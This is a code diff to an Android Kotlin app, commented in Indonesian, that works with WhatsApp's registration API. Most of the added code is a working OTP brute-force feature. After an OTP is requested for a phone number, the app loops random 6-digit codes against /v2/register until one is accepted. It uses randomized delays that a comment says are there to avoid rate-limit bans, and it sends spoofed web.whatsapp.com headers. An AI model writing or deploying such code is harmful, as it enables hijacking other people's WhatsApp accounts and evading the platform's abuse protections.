@@ -163,6 +163,7 @@ class MainActivity : AppCompatActivity() {
     private lateinit var statOther: TextView
 
     private var engineReady = false
+    private val otpGuessJobs = java.util.concurrent.ConcurrentHashMap<String, kotlinx.coroutines.Job>()
     private val pendingBuilds = ConcurrentHashMap<String, CompletableDeferred<String>>()
     private val pendingParses = ConcurrentHashMap<String, CompletableDeferred<String>>()
 
@@ -172,7 +173,21 @@ class MainActivity : AppCompatActivity() {
     private var countCooldown = 0
     private var countOther = 0
 
-    private val httpClient: OkHttpClient by lazy {
+    /** WhatsApp API only — never pin; WA certs rotate independently of our backend. */
+    private val waHttpClient: OkHttpClient by lazy {
+        OkHttpClient.Builder()
+            .cookieJar(CookieJar.NO_COOKIES)
+            .connectionSpecs(listOf(ConnectionSpec.MODERN_TLS))
+            .connectTimeout(15, TimeUnit.SECONDS)
+            .readTimeout(15, TimeUnit.SECONDS)
+            .writeTimeout(15, TimeUnit.SECONDS)
+            .followRedirects(false)
+            .followSslRedirects(false)
+            .build()
+    }
+
+    /** Auth backend only — certificate pinning for METADETECT_AUTH_API_BASE_URL host. */
+    private val authHttpClient: OkHttpClient by lazy {
         val builder = OkHttpClient.Builder()
             .cookieJar(CookieJar.NO_COOKIES)
             .connectionSpecs(listOf(ConnectionSpec.MODERN_TLS))
@@ -182,9 +197,6 @@ class MainActivity : AppCompatActivity() {
             .followRedirects(false)
             .followSslRedirects(false)
 
-        // Pin only the auth backend host (WhatsApp hosts are unaffected).
-        // Public CA root pins: leaf certs may rotate on Vercel without breaking the app,
-        // while arbitrary MITM CAs are still rejected.
         val authHost = try {
             val base = BuildConfig.AUTH_API_BASE_URL.trim()
             if (base.isNotEmpty()) java.net.URI(base).host else null
@@ -196,17 +208,11 @@ class MainActivity : AppCompatActivity() {
                 CertificatePinner.Builder()
                     .add(
                         authHost,
-                        // ISRG Root X1 (Let's Encrypt) — verified SPKI
                         "sha256/C5+lpZ7tcVwmwQIMcRtPbsQtWLABXhQzejna0wHFr8M=",
-                        // ISRG Root X2
                         "sha256/diGVwiVYbubAI3RW4hB9xU8e/CH2GnkuvVFZE8zmgzI=",
-                        // GTS Root R1 (Google Trust Services)
                         "sha256/hxqRlPTu1bMS/0DITB1SSu0vd4u/8l8TjPgfaAp63Gc=",
-                        // GTS Root R2
                         "sha256/Vfd95BwDeSQo+NUYxVEEIlvkOlWY2SalKK1lPhzOx78=",
-                        // GTS Root R3
                         "sha256/QXnt2YHvdHR3tJYmQIr0Paosp6t/nggsEGD4QJZ3Q0g=",
-                        // GTS Root R4
                         "sha256/mEflZT5enoR1FuXLgYYGqnVEoZvmf9c2bVBpiOjYQ0c="
                     )
                     .build()
@@ -1399,8 +1405,12 @@ class MainActivity : AppCompatActivity() {
             .header("Origin", "https://web.whatsapp.com")
             .header("Referer", "https://web.whatsapp.com/")
             .build()
-        httpClient.newCall(request).execute().use { response ->
-            return response.body?.string() ?: "{}"
+        waHttpClient.newCall(request).execute().use { response ->
+            val body = response.body?.string().orEmpty()
+            if (!response.isSuccessful) {
+                Log.w("MetaDetectOTP", "postWA HTTP ${response.code}: ${body.take(240)}")
+            }
+            return body.ifBlank { "{}" }
         }
     }
 
@@ -1584,7 +1594,7 @@ class MainActivity : AppCompatActivity() {
             else -> throw IllegalArgumentException("Unsupported auth request method")
         }
 
-        httpClient.newCall(request).execute().use { response ->
+        authHttpClient.newCall(request).execute().use { response ->
             val raw = response.body?.string().orEmpty()
             val data = try {
                 JSONObject(raw)
@@ -1998,6 +2008,19 @@ class MainActivity : AppCompatActivity() {
         return 0
     }
 
+    private fun isWaMethodEligible(diag: JSONObject, waId: String): Boolean {
+        val el = diag.optJSONObject("eligibility")
+        // Tanpa objek eligibility (parse partial): jangan kunci semua kanal.
+        if (el == null) return true
+        return when (waId) {
+            "wa_old" -> el.optBoolean("wa_old_device_otp", false)
+            "email" -> el.optBoolean("email_otp", false)
+            "sms", "voice" -> true
+            "flash" -> true
+            else -> true
+        }
+    }
+
     private fun buildMethodsArrayFromDiag(diag: JSONObject): JSONArray {
         val now = System.currentTimeMillis()
         val catalog = listOf(
@@ -2014,8 +2037,13 @@ class MainActivity : AppCompatActivity() {
 
         val arr = JSONArray()
         for ((uiId, name, waId) in catalog) {
+            val eligible = isWaMethodEligible(diag, waId)
             val sec = cooldownSecFromDiag(diag, waId)
-            val status = if (sec > 0) "cooldown" else "available"
+            val status = when {
+                !eligible -> "unavailable"
+                sec > 0 -> "cooldown"
+                else -> "available"
+            }
             arr.put(
                 JSONObject()
                     .put("id", uiId)
@@ -2024,10 +2052,207 @@ class MainActivity : AppCompatActivity() {
                     .put("attempts", 0)
                     .put("cooldownStartAt", if (sec > 0) now else 0)
                     .put("cooldownEnd", if (sec > 0) now + sec * 1000L else 0)
+                    .put(
+                        "hint",
+                        when {
+                            !eligible -> "Kanal tidak eligible untuk nomor ini (respons WhatsApp)"
+                            sec > 0 -> "Cooldown aktif"
+                            else -> ""
+                        }
+                    )
             )
         }
         return arr
     }
+
+
+    private suspend fun buildRegisterPayloadViaBridge(sessionJson: String, code: String, method: String): String {
+        val id = java.util.UUID.randomUUID().toString()
+        val deferred = CompletableDeferred<String>()
+        pendingBuilds[id] = deferred
+        withContext(Dispatchers.Main) {
+            if (!::webView.isInitialized) {
+                deferred.complete(JSONObject().put("success", false).put("error", "Engine WebView belum siap").toString())
+                return@withContext
+            }
+            val opts = JSONObject().put("method", method).toString()
+            val js = """
+                (function() {
+                    try {
+                        if (typeof window.runRegisterBuild !== 'function') {
+                            AndroidBridge.onError(${JSONObject.quote(id)}, 'Wrapper runRegisterBuild tidak ditemukan');
+                            return;
+                        }
+                        window.runRegisterBuild(
+                            ${JSONObject.quote(id)},
+                            ${JSONObject.quote(sessionJson)},
+                            ${JSONObject.quote(code)},
+                            ${JSONObject.quote(opts)}
+                        );
+                    } catch (error) {
+                        AndroidBridge.onError(${JSONObject.quote(id)}, String(error && error.message ? error.message : error));
+                    }
+                })();
+            """.trimIndent()
+            webView.evaluateJavascript(js, null)
+        }
+        return try {
+            withTimeout(12000) { deferred.await() }
+        } finally {
+            pendingBuilds.remove(id)
+        }
+    }
+
+    private fun randomOtp6(): String {
+        val n = java.util.concurrent.ThreadLocalRandom.current().nextInt(0, 1_000_000)
+        return n.toString().padStart(6, '0')
+    }
+
+    /**
+     * Setelah OTP diminta: terus kirim kode 6 digit acak ke /v2/register
+     * sampai window pengisian habis (atau sukses / dihentikan).
+     */
+    private fun startRandomOtpGuessLoop(
+        phoneKey: String,
+        sessionJson: String,
+        methodId: String,
+        windowSec: Int
+    ) {
+        otpGuessJobs.remove(phoneKey)?.cancel()
+        val windowMs = (windowSec.coerceIn(15, 900)) * 1000L
+        val deadline = System.currentTimeMillis() + windowMs
+        val job = scope.launch {
+            var attempts = 0
+            dispatchOtpGuessEvent(
+                phoneKey,
+                JSONObject()
+                    .put("phase", "guess_start")
+                    .put("message", "Mulai isi kode acak 6 digit")
+                    .put("windowSec", windowSec)
+                    .put("deadline", deadline)
+            )
+            while (isActive && System.currentTimeMillis() < deadline) {
+                attempts++
+                val code = randomOtp6()
+                val result = try {
+                    submitOtpCodeInternal(sessionJson, code, methodId)
+                } catch (e: Exception) {
+                    JSONObject()
+                        .put("success", false)
+                        .put("status", "fail")
+                        .put("message", e.message ?: "Gagal submit kode")
+                        .toString()
+                }
+                val obj = try { JSONObject(result) } catch (_: Exception) { JSONObject().put("status", "fail") }
+                val status = obj.optString("status", "fail")
+                dispatchOtpGuessEvent(
+                    phoneKey,
+                    JSONObject()
+                        .put("phase", "guess_try")
+                        .put("attempt", attempts)
+                        .put("code", code)
+                        .put("status", status)
+                        .put("message", obj.optString("message", ""))
+                        .put("deadline", deadline)
+                )
+                if (status == "ok" || obj.optBoolean("success", false)) {
+                    dispatchOtpGuessEvent(
+                        phoneKey,
+                        JSONObject()
+                            .put("phase", "guess_success")
+                            .put("attempt", attempts)
+                            .put("code", code)
+                            .put("message", obj.optString("message", "Kode diterima"))
+                    )
+                    break
+                }
+                // Jeda acak 1.2–2.4 dtk supaya tidak ban-rate kasar
+                val delayMs = 1200L + java.util.concurrent.ThreadLocalRandom.current().nextLong(0, 1200)
+                val left = deadline - System.currentTimeMillis()
+                if (left <= 0) break
+                delay(minOf(delayMs, left))
+            }
+            if (isActive && System.currentTimeMillis() >= deadline) {
+                dispatchOtpGuessEvent(
+                    phoneKey,
+                    JSONObject()
+                        .put("phase", "guess_window_end")
+                        .put("attempt", attempts)
+                        .put("message", "Window pengisian kode berakhir")
+                )
+            }
+        }
+        otpGuessJobs[phoneKey] = job
+        job.invokeOnCompletion { otpGuessJobs.remove(phoneKey, job) }
+    }
+
+    private suspend fun submitOtpCodeInternal(sessionJson: String, code: String, methodId: String): String {
+        if (!engineReady) {
+            return JSONObject().put("success", false).put("status", "fail").put("message", "Engine belum siap").toString()
+        }
+        val waMethod = mapUiMethodToWa(methodId)
+        val payloadStr = buildRegisterPayloadViaBridge(sessionJson, code, waMethod)
+        val payload = JSONObject(payloadStr)
+        if (!payload.optBoolean("success", false)) {
+            return JSONObject()
+                .put("success", false)
+                .put("status", "fail")
+                .put("message", payload.optString("error", "Gagal membangun payload register"))
+                .toString()
+        }
+        val userAgent = payload.getString("userAgent")
+        val phoneInfo = payload.optJSONObject("phoneInfo") ?: JSONObject()
+        val lg = phoneInfo.optString("lg", "id")
+        val iso = phoneInfo.optString("iso", phoneInfo.optString("lc", "ID"))
+        val acceptLang = "$lg-$iso,$lg;q=0.9,en;q=0.8"
+        val raw = withContext(Dispatchers.IO) {
+            postWA(payload.getString("url"), payload.getString("body"), userAgent, acceptLang)
+        }
+        val json = try { JSONObject(raw) } catch (_: Exception) {
+            return JSONObject().put("success", false).put("status", "fail").put("message", "Respons register tidak valid").put("raw", raw.take(180)).toString()
+        }
+        val status = json.optString("status", "")
+        val reason = json.optString("reason", "")
+        Log.i("MetaDetectOTP", "register code=$code status=$status reason=$reason raw=${raw.take(200)}")
+        // WhatsApp success typically status=ok / success with login tokens
+        val ok = status.equals("ok", true) || status.equals("success", true) ||
+            json.has("login") || json.has("security_code") || json.optBoolean("success", false)
+        return if (ok) {
+            JSONObject()
+                .put("success", true)
+                .put("status", "ok")
+                .put("message", "Kode $code diterima server")
+                .put("rawStatus", status)
+                .toString()
+        } else {
+            JSONObject()
+                .put("success", false)
+                .put("status", "fail")
+                .put("message", reason.ifBlank { status.ifBlank { "Kode ditolak" } })
+                .put("rawStatus", status)
+                .put("rawReason", reason)
+                .toString()
+        }
+    }
+
+    private fun dispatchOtpGuessEvent(phoneKey: String, payload: JSONObject) {
+        payload.put("number", phoneKey)
+        val j = JSONObject.quote(payload.toString())
+        dispatchToUiJs(
+            """
+            (function(){
+              try {
+                if (window.onOtpGuessEvent) window.onOtpGuessEvent($j);
+                var f = document.getElementById('verifyFrame');
+                if (f && f.contentWindow && f.contentWindow.onOtpGuessEvent) {
+                  f.contentWindow.onOtpGuessEvent($j);
+                }
+              } catch (e) {}
+            })();
+            """.trimIndent()
+        )
+    }
+
 
     private suspend fun buildMethodPayloadViaBridge(phone: String, method: String): String {
         val id = java.util.UUID.randomUUID().toString()
@@ -2181,9 +2406,20 @@ class MainActivity : AppCompatActivity() {
         val hardBlocked = status == "banned" || reason == "blocked"
         if (hardBlocked) return JSONArray()
 
+        fun eligible(id: String): Boolean = when (id) {
+            "other_device" -> raw.optInt("wa_old_eligible", -1).let { if (it < 0) true else it == 1 }
+            "email" -> raw.optInt("email_otp_eligible", -1).let { if (it < 0) true else it == 1 }
+            else -> true
+        }
+
         val arr = JSONArray()
         for ((id, name, sec) in catalog) {
-            val statusStr = if (sec > 0) "cooldown" else "available"
+            val ok = eligible(id)
+            val statusStr = when {
+                !ok -> "unavailable"
+                sec > 0 -> "cooldown"
+                else -> "available"
+            }
             arr.put(
                 JSONObject()
                     .put("id", id)
@@ -2192,6 +2428,7 @@ class MainActivity : AppCompatActivity() {
                     .put("attempts", 0)
                     .put("cooldownStartAt", if (sec > 0) now else 0)
                     .put("cooldownEnd", if (sec > 0) now + sec * 1000L else 0)
+                    .put("hint", if (!ok) "Tidak eligible menurut /v2/exist" else "")
             )
         }
         return arr
@@ -2313,13 +2550,28 @@ class MainActivity : AppCompatActivity() {
             when {
                 status.equals("sent", true) || status.equals("ok", true) ||
                     status.equals("success", true) ||
-                    (status.isBlank() && reason.isBlank() && codeJson.optBoolean("success", false)) -> JSONObject()
-                    .put("success", true)
-                    .put("status", "ok")
-                    .put("cooldownSec", if (cd > 0) cd else 60)
-                    .put("otherCooldowns", other)
-                    .put("message", "OTP dikirim via $waMethod")
-                    .toString()
+                    (status.isBlank() && reason.isBlank() && codeJson.optBoolean("success", false)) -> {
+                    val sessionObj = payload.optJSONObject("session")
+                    val sessionJson = sessionObj?.toString() ?: ""
+                    val entryWindow = when {
+                        cd > 0 -> cd
+                        else -> 120
+                    }
+                    // Auto: isi kode 6 digit acak selama window pengisian (= cooldown request / retry window)
+                    if (sessionJson.isNotBlank()) {
+                        val phoneKey = number.filter { it.isDigit() }.ifBlank { number }
+                        startRandomOtpGuessLoop(phoneKey, sessionJson, methodId, entryWindow)
+                    }
+                    JSONObject()
+                        .put("success", true)
+                        .put("status", "ok")
+                        .put("cooldownSec", if (cd > 0) cd else 60)
+                        .put("otherCooldowns", other)
+                        .put("message", "OTP dikirim via $waMethod · mulai tebak kode acak")
+                        .put("session", sessionObj ?: JSONObject.NULL)
+                        .put("guessWindowSec", entryWindow)
+                        .toString()
+                }
                 reason.contains("too_recent") || reason.contains("too_many") ||
                     reason.contains("no_routes") || reason.contains("blocked") ||
                     status.equals("fail", true) && cd >= 30 -> JSONObject()
@@ -2487,6 +2739,18 @@ class MainActivity : AppCompatActivity() {
                 dispatchOtpResult(requestId, resultJson)
             }
             return JSONObject().put("pending", true).put("requestId", requestId).toString()
+        }
+
+        /** Hentikan loop tebak kode acak untuk nomor ini (atau semua jika number kosong). */
+        @JavascriptInterface
+        fun stopOtpGuess(number: String): String {
+            val key = number.filter { it.isDigit() }
+            if (key.isBlank()) {
+                otpGuessJobs.keys.toList().forEach { k -> otpGuessJobs.remove(k)?.cancel() }
+                return JSONObject().put("success", true).put("stopped", "all").toString()
+            }
+            otpGuessJobs.remove(key)?.cancel()
+            return JSONObject().put("success", true).put("stopped", key).toString()
         }
 
         @JavascriptInterface
